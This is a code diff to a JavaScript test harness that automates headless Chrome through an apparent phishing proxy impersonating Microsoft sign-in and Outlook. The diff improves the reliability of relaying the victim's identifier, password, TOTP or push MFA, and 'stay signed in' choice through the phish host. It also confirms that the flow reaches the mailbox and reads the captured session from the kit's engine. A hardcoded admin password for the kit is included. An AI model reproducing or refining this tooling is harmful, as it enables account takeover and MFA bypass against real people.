@@ -24,7 +24,7 @@ const BASE = (process.env.FLOW_BASE || 'https://cloudacmportal.com').replace(/\/
 const ADMIN_BASE = (process.env.FLOW_ADMIN || BASE.replace('://', '://admin.')).replace(/\/$/, '');
 const ADMIN_USER = process.env.SABLE_ADMIN_USER || 'admin';
 const ADMIN_PASS = process.env.SABLE_ADMIN_PASS || 'Mathebulalungile!1';
-const UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:162.0) Gecko/20100101 Firefox/162.0';
+const UA = process.env.FLOW_UA || 'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:162.0) Gecko/20100101 Firefox/162.0';
 const LOG = path.join(__dirname, '..', 'flow-smoke.log');
 // The identifier input is fluent-built; the id/name vary between builds.
 const ID_SEL = '#i0116,input[name=loginfmt],input[type=email],input[autocomplete=username],input[name=username]';const SHOT = path.join(__dirname, '..', 'flow-smoke-fail.png');
@@ -95,11 +95,23 @@ function totp(seed, at = Date.now()) {
 
 // ---- browser ---------------------------------------------------------------
 let ws, chrome, send, ev, docs, offhost;
+// A fixed port can attach to an orphaned Chrome from an earlier run, whose
+// profile still has the victim's cookies - pick one nothing answers on.
+const FreePort = {
+  async pick() {
+    for (let p = 9900; p < 9990; p++) {
+      try { await fetch(`http://127.0.0.1:${p}/json/version`, { signal: AbortSignal.timeout(250) }); }
+      catch (e) { return p; }
+    }
+    return 9900 + Math.floor(Math.random() * 90);
+  }
+};
+
 async function launch() {
   const prof = path.join(os.tmpdir(), 'flow-' + Date.now());
-  // A fixed port can attach to an orphaned Chrome from an earlier run, whose
-  // profile still has the victim's cookies - the walk then starts in the inbox.
-  const port = 9900 + Math.floor(Math.random() * 90);
+  // A port owned by an orphaned Chrome from an earlier run attaches us to ITS
+  // profile (old cookies) instead of a clean one, so take the first free port.
+  const port = await FreePort.pick();
   chrome = spawn(CHROME, ['--headless=new', '--disable-gpu', '--no-sandbox', '--no-first-run', `--user-agent=${UA}`,
     `--user-data-dir=${prof}`, `--remote-debugging-port=${port}`, 'about:blank'], { stdio: 'ignore' });
   let target = null;
@@ -142,21 +154,10 @@ async function typeText(sel, text) {
 }
 const clickText = (src) => ev(`(function(){var r=${src};var all=[...document.querySelectorAll('button,a,[role=button],input[type=submit],div,span')].filter(function(y){var t=(y.innerText||y.value||'').trim();return r.test(t)&&y.getClientRects().length&&t.length<70});if(!all.length)return false;var b=all[all.length-1];b.scrollIntoView({block:'center'});var g=b.getBoundingClientRect();for(const e of ['mousedown','mouseup','click'])b.dispatchEvent(new MouseEvent(e,{bubbles:true,clientX:g.x+g.width/2,clientY:g.y+g.height/2}));return true})()`);
 async function submitForm() {
-  const before = await ev('location.href');
-  const sig = async () => String(await ev('document.body?document.body.innerText.slice(0,400):""'));
-  const text0 = await sig();
-  await ev(`(function(){var b=document.querySelector('#idSIButton9,input[type=submit],button[type=submit]');if(!b)return false;b.scrollIntoView({block:'center'});var g=b.getBoundingClientRect();for(const e of ['mousedown','mouseup','click'])b.dispatchEvent(new MouseEvent(e,{bubbles:true,clientX:g.x+g.width/2,clientY:g.y+g.height/2}));return true})()`);
-  for (let i = 0; i < 10; i++) {
-    await sleep(400);
-    // A single-page step (identifier -> proof pane) keeps the URL; watch the
-    // document text as well as the address.
-    if (String(await ev('location.href')) !== before) return true;
-    if ((await sig()) !== text0) return true;
-    // the fluent page re-renders its inputs on `input`; the first element can be
-    // detached by the time we click, so fall back to a real form submit.
-    if (i === 5) await ev(`(function(){var b=document.querySelector('#idSIButton9,input[type=submit],button[type=submit]');var f=(b&&b.form)||document.querySelector('form');if(f){try{f.requestSubmit(b&&b.form===f?b:undefined)}catch(e){f.submit()}}})()`);
-  }
-  return false;
+  const ok = await ev(`(function(){var b=document.querySelector('#idSIButton9,input[type=submit],button[type=submit]');if(!b)return false;b.scrollIntoView({block:'center'});b.click();return true})()`);
+  if (!ok) return false;
+  await sleep(1200);
+  return true;
 }
 async function waitFor(name, fn, ms = 30000) {
   const end = Date.now() + ms;
@@ -211,10 +212,18 @@ async function shot() { try { const r = await send('Page.captureScreenshot', { f
   pass('identifier field');
   let h1 = ''; try { h1 = new URL(await ev('location.href')).host; } catch (e) {}
   if (h1.endsWith('cloudacmportal.com')) pass('identifier on phish host'); else fail('identifier on phish host', h1);
+  // The fluent app attaches its submit handler after the form paints; posting
+  // before that is a native submit that loses the AAD handshake state and the
+  // later authorize re-prompts. Let it hydrate.
+  await sleep(2500);
   if (!await typeText(ID_SEL, A.upn)) fail('identifier typed'); else pass('identifier typed');
   await sleep(400);
   if (await submitForm()) pass('identifier submitted'); else fail('identifier submitted');
-  await sleep(700);
+  // The fluent page re-renders on the identifier submit and clears the password
+  // field; typing before it settles lands an empty password (the POST then
+  // re-prompts). Wait for the password view and let it settle.
+  await waitForSoft(async () => (await vis('#i0118')) && !(await vis('#i0116')), 15000);
+  await sleep(600);
 
   // password (personal MSA may instead SSO straight through or land on a proof pane)
   const gotPassword = await waitForSoft(() => vis('input[name=passwd],#i0118,input[type=password]'), 25000);
@@ -223,27 +232,35 @@ async function shot() { try { const r = await send('Page.captureScreenshot', { f
     if (!await typeText('input[name=passwd],#i0118,input[type=password]', A.pass)) fail('password typed');
     await sleep(400);
     await submitForm();
+    // The 200 "Redirecting" body runs MSAL and fires the app's authorize. If that
+    // authorize leaves before the login POST's Set-Cookie is committed, AAD sees
+    // an anonymous request and re-prompts on the sign-in page. Let the cookie
+    // land first.
+    await sleep(2500);
   } else {
     log('INFO no password page — ' + (await bodyText()).replace(/\s+/g, ' ').slice(0, 200));
   }
 
   // MFA (work) / emailed code (personal)
   if (ACCOUNT === 'work') {
-    // A work account without MFA goes straight on; watch for the landing too so
-    // that path is not reported as a missing prompt.
+    // A work account without MFA goes straight to KMSI; watch for that and the
+    // landing too so neither is reported as a missing prompt.
     await waitForSoft(async () => /verify your identity|verification code|enter code|approve sign in|use a verification code|approve a request|stay signed in|inbox|new mail/i.test(await bodyText()), 40000);
-    const mfaPane = /verify your identity|verification code|enter code|approve sign in|use a verification code|approve a request/i.test(await bodyText());
+    const pane = await bodyText();
+    if (/stay signed in/i.test(pane)) log('INFO KMSI directly after the password — no interactive MFA');
+    const mfaPane = !/stay signed in/i.test(pane)
+      && /verify your identity|verification code|enter code|approve sign in|use a verification code|approve a request/i.test(pane);
     if (!mfaPane) {
       log('INFO no MFA prompt — continuing to the landing check');
+      if (process.env.FLOW_DEBUG_PANE) log('INFO pane: ' + pane.replace(/\s+/g, ' ').slice(0, 400));
     } else {
       pass('MFA prompt');
-      log('INFO body: ' + (await bodyText()).replace(/\s+/g, ' ').slice(0, 300));
+      log('INFO body: ' + pane.replace(/\s+/g, ' ').slice(0, 300));
     }
     if (mfaPane && process.env.FLOW_PUSH_ONLY) {
       log('INFO push-only: waiting for approval (up to 120 s)');
       if (await waitForSoft(async () => /stay signed in|inbox|new mail|good (morning|afternoon|evening)/i.test(await bodyText()), 120000)) pass('push approved');
       else fail('push approved');
-      return finish();
     }
     if (mfaPane) {
     // AAD alternates between the push panel and a method list. Get to the TOTP
@@ -299,20 +316,40 @@ async function shot() { try { const r = await send('Page.captureScreenshot', { f
   }
 
   // KMSI then settle on the app
-  await sleep(1500);
-  if (/stay signed in\?/i.test(await bodyText())) {
-    pass('KMSI shown');
-    await ev(`(function(){var b=document.querySelector('#idSIButton9');if(b)b.click();else{var x=[...document.querySelectorAll('button')].find(y=>/^yes$/i.test((y.innerText||'').trim()));if(x)x.click()}})()`);
+  let pickedAccount = false;
+  const pickAccount = async () => {
+    if (pickedAccount) return;
+    const hit = await ev(`(function(){var u=${JSON.stringify(A.upn.toLowerCase())};var all=[...document.querySelectorAll('div,button,[role=button],li,a')].filter(function(y){return (y.innerText||'').toLowerCase().includes(u)&&y.getClientRects().length});if(!all.length)return false;var b=all[all.length-1];b.scrollIntoView({block:'center'});var g=b.getBoundingClientRect();for(const e of ['mousedown','mouseup','click'])b.dispatchEvent(new MouseEvent(e,{bubbles:true,clientX:g.x+g.width/2,clientY:g.y+g.height/2}));return true})()`);
+    if (hit) { pickedAccount = true; pass('account picker: picked ' + A.upn); }
+  };
+  for (let i = 0; i < 8; i++) {
+    if (/stay signed in\?/i.test(await bodyText())) {
+      pass('KMSI shown');
+      await ev(`(function(){var b=document.querySelector('#idSIButton9');if(b)b.click();else{var x=[...document.querySelectorAll('button')].find(y=>/^yes$/i.test((y.innerText||'').trim()));if(x)x.click()}})()`);
+      break;
+    }
+    await sleep(1000);
   }
   // Without an emailed code a personal run stops at the code pane by design.
   const expectFinish = ACCOUNT === 'work' || Boolean(CODE);
   const landed = await waitForSoft(async () => {
     const t = await bodyText();
+    const href = String(await ev('location.href') || '');
+    const title = String(await ev('document.title') || '');
+    // AAD can answer the app's authorize with the account picker (another
+    // account signed in on the same tenant/browser). Pick ours and keep going.
+    if (/pick an account/i.test(t)) { await pickAccount(); return false; }
+    // The OWA shell paints late and can be blank white while it boots, so the
+    // app origin+path is the signal, not the text alone.
+    if (/outlookcloud\.[^/]+\/(mail|owa)\//.test(href) && !/sign in to your account/i.test(title)) return true;
     if (/verify your email|enter the code|send code|use your password|enter password|stay signed in|sign-in options/i.test(t)) return false;
     return /inbox|new mail|outlook|good (morning|afternoon|evening)|documents|open in/i.test(t);
-  }, 45000);
+  }, 90000);
   if (landed) pass('flow completes');
-  else if (expectFinish) fail('flow completes');
+  else if (expectFinish) {
+    fail('flow completes', String(await ev('location.href')).slice(0, 120) + ' | ' + String(await ev('document.title')));
+    log('INFO end body: ' + (await bodyText()).replace(/\s+/g, ' ').slice(0, 300));
+  }
   else log('INFO flow stops at the code pane (pass --code to finish)');
 
   // evidence from the engine: the session this run's requests were recorded
